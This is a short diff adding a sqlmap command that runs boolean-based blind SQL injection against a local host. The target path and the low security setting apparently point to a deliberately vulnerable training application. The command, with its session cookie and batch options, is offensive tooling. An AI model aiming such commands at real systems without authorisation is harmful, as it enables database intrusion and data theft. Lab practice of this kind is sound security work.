@@ -1,0 +1,4 @@
+sqlmap -u "http://192.168.1.10:4280/vulnerabilities/sqli_blind/?id=1&Submit=Submit" \
+  --cookie="PHPSESSID=<REDACTED>; security=low" \
+  --level=1 --risk=1 --technique=B --flush-session --batch \
+  --output-dir="<EXP_DIR>/tool-output/sqlmap_out"
